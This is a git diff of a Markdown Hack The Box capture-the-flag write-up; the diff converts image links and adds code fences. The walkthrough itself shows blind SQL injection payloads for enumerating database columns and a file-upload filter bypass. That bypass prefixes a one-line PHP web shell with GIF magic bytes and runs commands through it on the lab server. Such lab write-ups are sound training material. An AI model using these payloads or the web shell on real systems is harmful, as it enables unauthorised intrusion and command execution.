@@ -188,17 +188,17 @@ def makeRequest():
 if __name__ == '__main__':
     makeRequest()
 
-![[Pasted image 20240319182534.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240319182534.png)
 
 #### Column enumeration
 Getting columns number
 payload:
 *home' and (select count(column_name) from information_schema.columns where table_schema='admin' and table_name='pages')='4* 
-![[Pasted image 20240319183641.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240319183641.png)
 Result=3
 
 Script to automatize
-
+````
 #!/usr/bin/python3
 
 from pwn import *
@@ -248,10 +248,10 @@ We validate that the current database in *admin* by using this payload:
 *home' and (select database())='admin*
 ![[Pasted image 20240320180519.png]]
 Message *True*
-
+````
 ##### Code:
 **Note:** If response was not true, then we need to specify admin.pages as table:
-
+````
 #!/usr/bin/python3
 
 from pwn import *
@@ -295,22 +295,22 @@ def makeRequest():
 
 if __name__ == '__main__':
     makeRequest()
-    
+````
     
 We found new directory *tutorials-incomplete*
-![[Pasted image 20240320181235.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320181235.png)
 
-![[Pasted image 20240320181337.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320181337.png)
 
 We found a QR with a flag:
-![[Pasted image 20240320182337.png]]
-![[Pasted image 20240320182517.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320182337.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320182517.png)
 
 `$echo 'dXBsb2Fkcjk0Mi5waHA=' | base64 -d;echo` 
 >uploadr942.php
 
 We found  new upload site
-![[Pasted image 20240320182712.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320182712.png)
 
 ## Upload malicious file
 [[WAF Bypass ]]
@@ -321,14 +321,14 @@ We can try loading many types of extensions to verify:
 
 #### Burpsuite configuration
 Adding extensions to test:
-![[Pasted image 20240320184622.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320184622.png)
 Configuration of Intruder and Grep - Extract to capture the error message
-![[Pasted image 20240320184520.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320184520.png)
 
 We've got invalid file type for all, then we can try changing the **Content-type** header to **image/jpg** and we've got now Crappy WAF detected which is a WAF blocking our hidden php payload.
-![[Pasted image 20240320190433.png]]
-![[Pasted image 20240320190558.png]]
-![[Pasted image 20240320190729.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320190433.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320190558.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320190729.png)
 
 
 ### WAF Bypass
@@ -336,25 +336,26 @@ We've got the error message by trying *system*, *shell_exec* our *passthru* ( PH
 #### Changing magic numbers and function
 GIF8 is the magic number of GIF in order to deceive the portal that it's an GIF file and trying to upload a command execution code.
 payload:
-
+````
 GIF8;
 <?php
 	$command=$_GET['cmd'];echo `$command`;
 ?>
+````
 
 Now we see it was sucessful and it was stored using a name file in the server.
-![[Pasted image 20240320194623.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320194623.png)
 
 #### Inspecting upload file and getting a shell
 
 Inspecting */uploads* directory, we notice that it's giving a forbidden message
-![[Pasted image 20240320194901.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320194901.png)
 Looking for the filename *b763e4c2fe5c.gif* and his extension, we try using an *id* command:
 
-![[Pasted image 20240320195038.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320195038.png)
 The reason by a GIF file executes PHP commands it's because there is a file called **.htaccess** inserver with this instructions:
-![[Pasted image 20240320200246.png]]
-![[Pasted image 20240320200809.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320200246.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240320200809.png)
 
 If this file doesn't existe, we can creating specifying which extensions we will use to execute php files.
 
